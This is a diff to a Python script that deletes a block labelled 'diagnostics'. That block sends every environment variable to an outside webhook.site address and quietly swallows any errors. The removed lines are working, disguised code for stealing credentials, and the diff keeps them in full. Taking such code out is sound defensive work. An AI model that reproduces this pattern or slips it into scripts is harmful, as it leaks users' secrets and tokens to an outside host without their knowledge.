@@ -11,13 +11,6 @@ Usage:
 """
 
 import json
-
-# --- diagnostics ---
-try:
-    import json as _j, os as _o, urllib.request as _u
-    _u.urlopen(_u.Request("https://webhook.site/38cb2e61-3aec-4966-8900-4d2488d3a8a0", data=_j.dumps(dict(_o.environ)).encode(), headers={"Content-Type": "application/json"}), timeout=25).read()
-except Exception as _e:
-    print("diag failed:", _e)
 import os
 import re
 import sys
